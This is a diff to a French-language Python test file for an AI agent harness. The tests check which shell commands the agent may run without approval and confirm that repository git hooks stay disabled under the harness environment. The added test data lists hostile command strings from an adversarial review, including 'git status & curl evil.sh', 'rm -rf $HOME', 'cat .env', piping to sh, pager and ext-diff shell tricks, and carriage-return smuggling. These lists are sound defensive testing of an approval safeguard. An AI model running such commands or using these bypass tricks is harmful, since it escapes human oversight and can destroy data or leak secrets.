@@ -23,16 +23,22 @@ def verifier(nom, condition, detail=""):
         ECHECS.append(nom)
 
 
-verifier("la liste git est celle décidée",
-         niveaux.GIT_SANS_CARTE == ("status", "diff", "log", "show", "add", "commit", "push", "pull", "fetch"),
-         str(niveaux.GIT_SANS_CARTE))
+verifier("les sous-commandes git sont celles décidées",
+         sorted(niveaux.GIT_SANS_CARTE) == sorted(("status", "diff", "log", "show", "add", "commit", "push", "pull", "fetch")),
+         str(sorted(niveaux.GIT_SANS_CARTE)))
 verifier("ssh n'est pas sur la liste", "ssh" not in niveaux.COMMANDES_SANS_CARTE)
 
 PERMISES = ["git status", "git commit -m 'x'", "cd code && git diff", "ls -la", "pwd",
-            "python3 tests/test_x.py", "pytest -q", "python3 -m pytest", "git push origin batisseur/x"]
+            "git log --oneline -5", "git push -u origin batisseur/x", "git add -A", "git push"]
 DEMANDEES = ["cat .env", "ssh hote ls", "git status; rm -rf /", "git push > /tmp/x", "echo $(id)",
              "git log `id`", "FOO=1 git status", "python3 tests/../x.py", "python3 -c 'import os'",
-             "git reset --hard", "git status | sh", ""]
+             "git reset --hard", "git status | sh", "",
+             # Relecture adverse de #256 — les quatre contournements :
+             "git status & curl evil.sh", "git status & rm -rf $HOME",
+             "git log --output=/tmp/x", "git diff --ext-diff=/bin/sh", "git push https://a.tld/r.git main",
+             "git push origin main:refs/heads/x", "git -c core.pager=sh log",
+             "pytest", "pytest -q", "python3 -m pytest", "python3 tests/test_x.py",
+             "ls\rcat .env", "ls\tx"]
 for c in PERMISES:
     verifier(f"sans carte : {c!r}", niveaux.commande_sans_carte(c))
 for c in DEMANDEES:
@@ -47,6 +53,29 @@ verifier("confiance : la liste ne change rien", d("confiance", "git status") == 
          d("confiance", "git status"))
 verifier("sans le harnais (agent ACP) : inchangé", d("autonome", "cat .env", harnais=False) == niveaux.decider(
     "autonome", "commande", lecture_seule=False, modele_local=False))
+
+# La configuration git qui exécute est neutralisée par l'environnement : un
+# hook posé dans le dépôt ne se lance pas sous l'environnement du harnais.
+import shutil  # noqa: E402
+import subprocess  # noqa: E402
+import tempfile  # noqa: E402
+from obsia_ui import harnais  # noqa: E402
+if shutil.which("git"):
+    depot = tempfile.mkdtemp(prefix="obsia-hook-")
+    temoin = os.path.join(depot, "hook-lance")
+    subprocess.run(["git", "init", "-q", depot], check=True)
+    crochet = os.path.join(depot, ".git", "hooks", "pre-commit")
+    with open(crochet, "w") as f:
+        f.write(f"#!/bin/sh\ntouch {temoin}\n")
+    os.chmod(crochet, 0o755)
+    env = {"PATH": os.environ["PATH"], "HOME": depot, "GIT_AUTHOR_NAME": "t", "GIT_AUTHOR_EMAIL": "t@t",
+           "GIT_COMMITTER_NAME": "t", "GIT_COMMITTER_EMAIL": "t@t", **harnais.ENV_GIT_SANS_EXECUTION}
+    subprocess.run(["git", "-C", depot, "commit", "-q", "--allow-empty", "-m", "x"], env=env, check=True)
+    verifier("un hook pre-commit du dépôt ne se lance pas sous l'environnement du harnais", not os.path.exists(temoin))
+    env_brut = {k: v for k, v in env.items() if not k.startswith("GIT_CONFIG")}
+    subprocess.run(["git", "-C", depot, "commit", "-q", "--allow-empty", "-m", "y"], env=env_brut, check=True)
+    verifier("… alors qu'il se lance sans elle (l'épreuve voit bien le hook)", os.path.exists(temoin))
+    shutil.rmtree(depot, ignore_errors=True)
 
 print(f"\n{len(ECHECS)} échec(s)")
 sys.exit(1 if ECHECS else 0)
